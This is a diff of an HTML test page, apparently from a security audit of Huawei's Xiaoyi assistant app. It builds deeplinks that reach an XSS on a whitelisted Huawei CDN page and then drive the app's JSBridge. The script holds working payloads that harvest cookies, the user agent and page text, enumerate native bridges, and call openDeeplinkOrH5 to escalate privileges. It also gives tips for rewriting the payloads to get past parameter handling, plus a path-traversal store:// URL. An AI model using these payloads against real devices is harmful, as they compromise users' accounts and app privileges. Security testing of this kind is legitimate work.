@@ -36,87 +36,119 @@
   pre { background:var(--code); padding:12px; border-radius:6px; overflow-x:auto; margin:8px 0 0; white-space:pre-wrap; word-break:break-all; }
   .urlbox { margin-top:8px; font-size:12px; color:var(--sub); word-break:break-all; }
   .hint { background:#f0f6ff; border-left:3px solid #1f6feb; padding:10px 12px; border-radius:4px; font-size:13px; margin-top:10px; }
+  .warnbox { background:#fff8e6; border-left:3px solid #f0a020; padding:10px 12px; border-radius:4px; font-size:13px; margin-top:10px; }
   .grid { display:grid; grid-template-columns:1fr 1fr; gap:10px; }
   @media (max-width:640px){ .grid{ grid-template-columns:1fr; } }
 </style>
 </head>
 <body>
 <div class="wrap">
+
 <h1>华为小艺 Web 组件安全测试页</h1>
 <p class="lead">
-  审计对象：<code>com.huawei.hmos.vassistant</code>　|　测试链路：外部 deeplink → VoiceAbility 门禁 → CustomWebPage / ExternalWebPage → 白名单域名 XSS → JSBridge<br>
-  判定方式：<code>hdc shell "hilog -x" | Select-String "CLOUDXLAB_ATTACK"</code>　+　屏幕可见标记
+  审计对象：<code>com.huawei.hmos.vassistant</code>　|　链路：外部 deeplink → VoiceAbility 门禁 → CustomWebPage → 白名单域名 XSS → JSBridge<br>
+  判定：<code>hdc shell "hilog -x" | Select-String "CLOUDXLAB_ATTACK"</code>　+　屏幕可见标记
 </p>
+
 <!-- ================= A. 门禁与白名单 ================= -->
 <section>
   <h2>A. 调用方门禁与 URL 白名单</h2>
+
   <div class="item">
     <span class="tag t-info">A1</span><span class="name">page=CustomWebPage（无 launchFrom）</span>
     <p class="desc">URL 取自 <code>want.parameters.url</code>，而 deeplink 只有 <code>uri</code> → srcUri 为空</p>
     <a class="btn" href="vassistant://voice/main?page=CustomWebPage&url=https://www.baidu.com">A1 点击</a>
     <p class="exp"><b>预期：</b>白屏（<code>VoiceAbility.ets:1556</code> <code>params.uri = want.parameters.url = undefined</code>）</p>
   </div>
+
   <div class="item">
     <span class="tag t-ok">A2</span><span class="name">launchFrom=deepResearch + javascript: 协议</span>
-    <p class="desc">验证 <code>isInWhiteList</code> 的协议校验（<code>URLUtil.isHttpsURL</code>）</p>
+    <p class="desc">验证协议校验（<code>URLUtil.isHttpsURL</code>）</p>
     <a class="btn" href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=javascript:document.write(111)">A2 点击</a>
     <p class="exp"><b>预期：</b>拦截 → 白屏 + 日志 <code>deepResearch hot start blocked</code></p>
   </div>
+
   <div class="item">
     <span class="tag t-ok">A3</span><span class="name">launchFrom=deepResearch + 非白名单域名</span>
-    <p class="desc">验证域名白名单（<code>www.baidu.com</code> 不在 <code>webview_whitelist_base</code>）</p>
+    <p class="desc"><code>www.baidu.com</code> 不在 <code>webview_whitelist_base</code></p>
     <a class="btn" href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https://www.baidu.com">A3 点击</a>
-    <p class="exp"><b>预期：</b>拦截 → 白屏 + 日志 <code>deepResearch hot start blocked</code></p>
+    <p class="exp"><b>预期：</b>拦截 → 白屏</p>
   </div>
+
   <div class="item">
     <span class="tag t-warn">A4</span><span class="name">launchFrom=deepResearch + 白名单域名（对照组）</span>
-    <p class="desc">白名单域名可通过，请求会附带 <code>x-ac</code>（华为账号 authCode，<code>WebPage.ets:370</code>）</p>
+    <p class="desc">白名单域名可通过，请求附带 <code>x-ac</code>（华为账号 authCode，<code>WebPage.ets:370</code>）</p>
     <a class="btn primary" href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https://h5hosting-drcn.dbankcdn.cn/sandbox/cch5/huaweipay/marketActions_mar25_hwcOpen/index.html">A4 点击（白名单）</a>
     <p class="exp"><b>预期：</b>✅ 正常渲染（已实测）→ 抓包可见 <code>x-ac</code></p>
   </div>
+
   <div class="item">
     <span class="tag t-ok">A5</span><span class="name">page=ExternalWebPage + 非白名单域名</span>
-    <p class="desc"><code>parseWebParameters()</code> 会置 <code>fromDeepLink=true</code> → <code>ExternalWebManager.ets:177</code> 白名单生效</p>
+    <p class="desc"><code>parseWebParameters()</code> 置 <code>fromDeepLink=true</code> → <code>ExternalWebManager.ets:177</code> 白名单生效</p>
     <a class="btn" href="vassistant://voice/main?page=ExternalWebPage&url=https://www.baidu.com">A5 点击</a>
     <p class="exp"><b>预期：</b>拦截（<code>loadUrl blocked: deeplink url not in whitelist</code>）</p>
   </div>
 </section>
+
 <!-- ================= B. 白名单域名 XSS ================= -->
 <section>
   <h2>B. 白名单域名 XSS（已实测可执行）</h2>
   <p class="desc" style="margin-top:-6px">
-    注入点：<code>h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html?type=openH5Page&url=<JS></code>
-    （该域名在 <code>webview_whitelist_extension</code> 内）
+    注入点：<code>h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html?type=openH5Page&amp;url=&lt;JS&gt;</code>
   </p>
+
   <div class="item">
     <span class="tag t-bad">B1</span><span class="name">基础执行确认（视觉标记）</span>
-    <p class="desc">验证 <code>javascript:</code> 在小艺 CustomWebPage 内执行</p>
+    <p class="desc">已实测可执行，作为后续 payload 的基线</p>
     <a class="btn" id="b1" href="#">B1 点击</a>
-    <p class="exp"><b>预期：</b>✅ 屏幕显示红色 <code>CLOUDXLAB_MARKER_XSS</code>（已实测）</p>
+    <p class="exp"><b>预期：</b>✅ 屏幕显示红色 <code>CLOUDXLAB_MARKER_XSS</code></p>
   </div>
+
   <div class="item">
-    <span class="tag t-bad">B2</span><span class="name">完整探测（cookie / DOM / UA / 桥枚举 / 桥调用）</span>
-    <p class="desc">全部结果输出到 hilog，无需服务器</p>
+    <span class="tag t-bad">B2</span><span class="name">环境探测（cookie / UA / DOM）</span>
+    <p class="desc">无 <code>&amp;</code> 字符，未编码内层参数（与已验证成功的 B1 同格式）</p>
     <a class="btn primary" id="b2" href="#">B2 点击</a>
-    <p class="exp"><b>预期：</b>hilog 出现 <code>CLOUDXLAB_ATTACK:cookie=...</code>、<code>bridges=[...]</code>、<code>openDeeplinkOrH5=success/blocked</code></p>
+    <p class="exp"><b>预期：</b>hilog 出现 <code>cookie=</code>、<code>ua=</code>、<code>dom=</code></p>
   </div>
+
   <div class="item">
-    <span class="tag t-bad">B3</span><span class="name">内跳测试（isInnerJump → startVoiceAbility）</span>
-    <p class="desc">验证 XSS 页面能否借内跳拉起 VoiceAbility（<code>ExternalWebManager.ets:191-193</code>）</p>
+    <span class="tag t-bad">B3</span><span class="name">JSBridge 枚举</span>
+    <p class="desc">枚举非可枚举属性（<code>registerJavaScriptProxy</code> 注册的桥）</p>
     <a class="btn" id="b3" href="#">B3 点击</a>
-    <p class="exp"><b>预期：</b>跳转到新 CustomWebPage，但 <b>URL 丢失 → 白屏</b>（内跳只传 <code>uri</code>，<code>parsePageUrl</code> 读 <code>want.parameters.url</code>）</p>
+    <p class="exp"><b>预期：</b>hilog 出现 <code>bridges=["HiSearchNative","_localWebNativeFile",...]</code></p>
   </div>
+
   <div class="item">
     <span class="tag t-bad">B4</span><span class="name">桥调用：以小艺身份拉起任意 deeplink</span>
     <p class="desc"><code>HiSearchNative.openDeeplinkOrH5</code> 无来源校验（<code>WebPage.ets:499-531</code>）</p>
     <a class="btn" id="b4" href="#">B4 点击</a>
     <p class="exp"><b>预期：</b>hilog 出现 <code>openDeeplinkOrH5=success</code> → 权限提升实锤</p>
   </div>
+
+  <div class="item">
+    <span class="tag t-bad">B5</span><span class="name">内跳测试（CustomWebPage 页面发起 vassistant:// 导航）</span>
+    <p class="desc">验证 XSS 页面能否借内跳拉起 VoiceAbility。注意：<code>CustomWebPage</code> 走的是 <code>WebPage.ets:436-453 onWebLoadIntercept</code>，<b>不是</b> <code>ExternalWebManager</code> 的 <code>isInnerJump</code></p>
+    <a class="btn" id="b5" href="#">B5 点击</a>
+    <p class="exp"><b>预期：</b>被 <code>onWebLoadIntercept</code> 拦截 → <code>jumpToBrowser()</code> 跳系统浏览器 → 浏览器再次拉起小艺（浏览器在白名单）→ 但 URL 丢失（内跳只传 <code>uri</code>）→ <b>白屏</b></p>
+  </div>
+
+  <div class="item">
+    <span class="tag t-warn">B6</span><span class="name">完整探测（内层参数编码版）</span>
+    <p class="desc">含 <code>&amp;&amp;</code> 的 payload 需编码内层参数；若 H5 页面未对 url 参数解码则此条不生效</p>
+    <a class="btn" id="b6" href="#">B6 点击</a>
+    <p class="exp"><b>预期：</b>与 B2-B4 等效；若无效说明 H5 页面不解码 url 参数（以 B2-B4 为准）</p>
+  </div>
+
   <div class="hint">
     <b>判定命令：</b>
     <pre>hdc shell "hilog -x" | Select-String "CLOUDXLAB_ATTACK"</pre>
   </div>
+  <div class="warnbox">
+    <b>若 B2-B5 无输出但 B1 正常：</b>说明内层 <code>url=</code> 参数不能含 <code>&amp;</code>（H5 页面未解码），
+    请把 payload 中的 <code>&amp;&amp;</code> 改写为嵌套 <code>if</code>、<code>&amp;</code> 改写为 <code>%26</code> 后重试。
+  </div>
 </section>
+
 <!-- ================= C. 协议与外部跳转 ================= -->
 <section>
   <h2>C. 协议与外部跳转测试</h2>
@@ -153,76 +185,110 @@
     </div>
   </div>
 </section>
+
 <!-- ================= D. 生成的 URL ================= -->
 <section>
   <h2>D. 实际生成的 deeplink（便于复制/核对）</h2>
-  <p class="desc" style="margin-top:-6px">B1-B4 的 URL 由脚本自动编码生成，避免手工编码出错</p>
+  <p class="desc" style="margin-top:-6px">B1-B6 由脚本自动生成，仅对外层 deeplink 的 <code>url=</code> 做整体编码</p>
   <div id="urls"></div>
 </section>
+
 </div>
+
 <script>
 /* ============ 工具函数 ============ */
-// 构造 H5 注入点 URL（内层 url= 需编码）
-function h5Inject(jsCode) {
-  return 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html'
-       + '?type=openH5Page&url=' + encodeURIComponent(jsCode);
+var H5 = 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html';
+
+// 内层 url= 不编码（与已实测成功的 B1 同格式），要求 JS 不含 &
+function h5Raw(js) {
+  return H5 + '?type=openH5Page&url=' + js;
 }
-// 构造小艺 deeplink（外层 url= 需整体编码）
+// 内层 url= 编码（支持含 & 的 JS，要求 H5 页面解码参数）
+function h5Enc(js) {
+  return H5 + '?type=openH5Page&url=' + encodeURIComponent(js);
+}
+// 外层 deeplink：url= 整体编码
 function deeplink(targetUrl) {
-  return 'vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url='
-       + encodeURIComponent(targetUrl);
+  return 'vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=' + encodeURIComponent(targetUrl);
 }
-/* ============ Payload 定义 ============ */
+
 var T = 'CLOUDXLAB_ATTACK:';
+
+/* ============ Payload（均以 javascript: 开头，均不含 & 字符） ============ */
+
 // B1 视觉标记
-var JS_MARK = "document.write('<h1 style=\"color:red;font-size:40px\">CLOUDXLAB_MARKER_XSS</h1>')";
-// B2 完整探测
-var JS_PROBE = "(function(){"
-  + "console.log('" + T + "stage=probe_start');"
+var JS_B1 = "javascript:document.write('<h1 style=\"color:red;font-size:40px\">CLOUDXLAB_MARKER_XSS</h1>')";
+
+// B2 环境探测（无 &）
+var JS_B2 = "javascript:"
+  + "console.log('" + T + "stage=env_start');"
   + "console.log('" + T + "url='+location.href);"
   + "console.log('" + T + "ua='+navigator.userAgent);"
   + "console.log('" + T + "cookie='+document.cookie);"
   + "console.log('" + T + "dom='+document.body.innerText.substring(0,800));"
-  + "var b=[];try{Object.getOwnPropertyNames(window).forEach(function(n){try{if(window[n]&&typeof window[n]==='object'&&n!=='window'){b.push(n)}}catch(e){}})}catch(e){}"
+  + "console.log('" + T + "stage=env_done')";
+
+// B3 桥枚举（无 &，用嵌套 if 代替 &&）
+var JS_B3 = "javascript:"
+  + "var b=[];"
+  + "Object.getOwnPropertyNames(window).forEach(function(n){"
+  + "try{var v=window[n];"
+  + "if(v){if(typeof v=='object'){if(n!='window'){b.push(n)}}}}"
+  + "catch(e){}});"
   + "console.log('" + T + "bridges='+JSON.stringify(b));"
   + "['HiSearchNative','HiVoiceInterface','_localWebNativeFile','_localWebNative'].forEach(function(n){"
-  + "try{var o=window[n];if(o){console.log('" + T + "methods='+n+':'+JSON.stringify(Object.getOwnPropertyNames(o)))}else{console.log('" + T + "missing='+n)}}"
-  + "catch(e){console.log('" + T + "err='+n+':'+e.message)}});"
-  + "console.log('" + T + "stage=probe_done');"
-  + "})()";
-// B3 内跳测试
-var JS_INNERJUMP = "(function(){"
-  + "console.log('" + T + "innerjump=start');"
-  + "location.href='vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url='"
-  + "+encodeURIComponent('https://www.baidu.com');"
-  + "})()";
-// B4 桥调用（权限提升）
-var JS_BRIDGE = "(function(){"
-  + "console.log('" + T + "bridge=start');"
+  + "try{var o=window[n];"
+  + "if(o){console.log('" + T + "methods='+n+':'+JSON.stringify(Object.getOwnPropertyNames(o)))}"
+  + "else{console.log('" + T + "missing='+n)}}"
+  + "catch(e){console.log('" + T + "err='+n+':'+e.message)}})";
+
+// B4 桥调用（无 &）
+var JS_B4 = "javascript:"
+  + "console.log('" + T + "stage=bridge_start');"
+  + "try{window.HiSearchNative.openDeeplinkOrH5('com.huawei.hmos.browser','','https://example.com/');"
+  + "console.log('" + T + "openDeeplinkOrH5=success')}"
+  + "catch(e){console.log('" + T + "openDeeplinkOrH5=blocked:'+e.message)}";
+
+// B5 内跳（无 &，只带 page 参数）
+var JS_B5 = "javascript:"
+  + "console.log('" + T + "stage=innerjump_start');"
+  + "location.href='vassistant://voice/main?page=CustomWebPage'";
+
+// B6 完整探测（内层编码版，含 &&）
+var JS_B6 = "javascript:(function(){"
+  + "console.log('" + T + "stage=full_start');"
+  + "console.log('" + T + "cookie='+document.cookie);"
+  + "console.log('" + T + "ua='+navigator.userAgent);"
+  + "var b=[];try{Object.getOwnPropertyNames(window).forEach(function(n){"
+  + "try{if(window[n]&&typeof window[n]==='object'&&n!=='window'){b.push(n)}}catch(e){}})}catch(e){}"
+  + "console.log('" + T + "bridges='+JSON.stringify(b));"
   + "try{window.HiSearchNative.openDeeplinkOrH5('com.huawei.hmos.browser','','https://example.com/');"
   + "console.log('" + T + "openDeeplinkOrH5=success')}catch(e){console.log('" + T + "openDeeplinkOrH5=blocked:'+e.message)}"
-  + "try{window.HiSearchNative.jumpToShoppingPage&&window.HiSearchNative.jumpToShoppingPage('https://example.com/');"
-  + "console.log('" + T + "jumpToShoppingPage=success')}catch(e){console.log('" + T + "jumpToShoppingPage=blocked:'+e.message)}"
+  + "console.log('" + T + "stage=full_done');"
   + "})()";
-/* ============ 绑定 B1-B4 ============ */
+
+/* ============ 绑定 B1-B6 ============ */
 var TESTS = [
-  { id:'b1', js:JS_MARK,      label:'B1 基础执行' },
-  { id:'b2', js:JS_PROBE,     label:'B2 完整探测' },
-  { id:'b3', js:JS_INNERJUMP, label:'B3 内跳测试' },
-  { id:'b4', js:JS_BRIDGE,    label:'B4 桥调用' }
+  { id:'b1', label:'B1 基础执行',   url: deeplink(h5Raw(JS_B1)) },
+  { id:'b2', label:'B2 环境探测',   url: deeplink(h5Raw(JS_B2)) },
+  { id:'b3', label:'B3 桥枚举',     url: deeplink(h5Raw(JS_B3)) },
+  { id:'b4', label:'B4 桥调用',     url: deeplink(h5Raw(JS_B4)) },
+  { id:'b5', label:'B5 内跳测试',   url: deeplink(h5Raw(JS_B5)) },
+  { id:'b6', label:'B6 完整探测(编码)', url: deeplink(h5Enc(JS_B6)) }
 ];
+
 var urlBox = document.getElementById('urls');
-TESTS.forEach(function(t) {
-  var url = deeplink(h5Inject(t.js));
+TESTS.forEach(function (t) {
   var el = document.getElementById(t.id);
-  if (el) { el.href = url; }
+  if (el) { el.href = t.url; }
   var div = document.createElement('div');
   div.className = 'item';
   div.innerHTML = '<span class="tag t-info">' + t.label + '</span>'
-    + '<div class="urlbox"><code>' + url.replace(/</g,'<').replace(/>/g,'>') + '</code></div>';
+    + '<div class="urlbox"><code>' + t.url.replace(/</g, '&lt;').replace(/>/g, '&gt;') + '</code></div>';
   urlBox.appendChild(div);
 });
-/* ============ 绑定 C 组按钮 ============ */
+
+/* ============ C 组按钮 ============ */
 document.getElementById('c1').addEventListener('click', function () {
   window.open('https://m.huya.com/?fromWebpc=1729578584217');
 });
@@ -239,5 +305,6 @@ document.getElementById('c5').addEventListener('click', function () {
   window.open('store://enterprise/manifest?url=/../https://www.baidu.com');
 });
 </script>
+
 </body>
 </html>
